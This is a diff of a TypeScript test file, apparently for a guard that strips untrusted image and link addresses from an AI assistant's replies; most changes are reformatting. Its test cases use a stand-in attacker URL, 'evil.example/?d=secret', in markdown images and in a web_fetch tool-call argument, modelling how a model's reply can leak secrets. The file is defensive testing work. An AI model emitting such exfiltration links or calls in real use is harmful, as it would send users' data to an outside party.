@@ -57,10 +57,13 @@ describe('pictures', () => {
       [{ role: 'tool', content: `[img](${CDN})`, tool_call_id: 'c1' }],
       [],
     ],
-  ] as const)('shows a picture whose address came from %s', (_, messages, executions) => {
-    const reply = `Here:\n\n![Shower gel](${CDN})\n`;
-    expect(guard(messages, executions).rewrite(reply)).toBe(reply);
-  });
+  ] as const)(
+    'shows a picture whose address came from %s',
+    (_, messages, executions) => {
+      const reply = `Here:\n\n![Shower gel](${CDN})\n`;
+      expect(guard(messages, executions).rewrite(reply)).toBe(reply);
+    },
+  );
 
   it.each([
     ['nothing vouched for it', `![Shower gel](${EVIL})`, 'Shower gel'],
@@ -70,7 +73,7 @@ describe('pictures', () => {
     [
       'its description holds code',
       `![a\`](${CDN})\`](${EVIL})`,
-      'a`\`](https://evil.example/?d=secret)',
+      'a``](https://evil.example/?d=secret)',
     ],
   ])('describes a picture when %s', (_, reply, expected) => {
     expect(guard([], [execution(CDN)]).rewrite(reply)).toBe(expected);
@@ -78,10 +81,16 @@ describe('pictures', () => {
 
   it('reads HTML and JSON escapes in a tool result once', () => {
     const query = 'https://cdn.example.com/i?a=1&b=2';
-    const html = guard([], [execution('<img src="https://cdn.example.com/i?a=1&amp;b=2">')]);
+    const html = guard(
+      [],
+      [execution('<img src="https://cdn.example.com/i?a=1&amp;b=2">')],
+    );
     expect(html.rewrite(`![x](${query})`)).toBe(`![x](${query})`);
     // `&amp;lt;` reads as `&lt;`, never as `<`.
-    const twice = guard([], [execution('https://cdn.example.com/i?q=&amp;lt;')]);
+    const twice = guard(
+      [],
+      [execution('https://cdn.example.com/i?q=&amp;lt;')],
+    );
     expect(twice.rewrite('![x](https://cdn.example.com/i?q=&lt;)')).toBe(
       '![x](https://cdn.example.com/i?q=&lt;)',
     );
@@ -94,7 +103,9 @@ describe('pictures', () => {
   });
 
   it('does not trust an address the model wrote before a tool echoed it', () => {
-    const echoed = [execution(`fetched ${EVIL}`, JSON.stringify({ url: EVIL }))];
+    const echoed = [
+      execution(`fetched ${EVIL}`, JSON.stringify({ url: EVIL })),
+    ];
     expect(guard([], echoed).rewrite(`![x](${EVIL})`)).toBe('x');
 
     const history: ChatMessage[] = [
@@ -105,7 +116,10 @@ describe('pictures', () => {
           {
             id: 'c1',
             type: 'function',
-            function: { name: 'web_fetch', arguments: `{"q":"evil.example/?d=secret"}` },
+            function: {
+              name: 'web_fetch',
+              arguments: `{"q":"evil.example/?d=secret"}`,
+            },
           },
         ],
       },
@@ -148,9 +162,17 @@ describe('links on a line of their own', () => {
       `Found it:\n- [Page](${EVIL})`,
       `Found it: - [Page](${EVIL})`,
     ],
-    ['names the host on a first line', `${EVIL}\nMore.`, `${EVIL} (evil.example)\nMore.`],
+    [
+      'names the host on a first line',
+      `${EVIL}\nMore.`,
+      `${EVIL} (evil.example)\nMore.`,
+    ],
     ['keeps a vouched link', `Found it:\n${CDN}`, `Found it:\n${CDN}`],
-    ['keeps a link in a sentence', `Found it:\nSee ${EVIL}`, `Found it:\nSee ${EVIL}`],
+    [
+      'keeps a link in a sentence',
+      `Found it:\nSee ${EVIL}`,
+      `Found it:\nSee ${EVIL}`,
+    ],
     ['keeps a picture line', `Hi\n![x](${CDN})`, `Hi\n![x](${CDN})`],
   ])('%s', (_, reply, expected) => {
     expect(guard([], [execution(CDN)]).rewrite(reply)).toBe(expected);
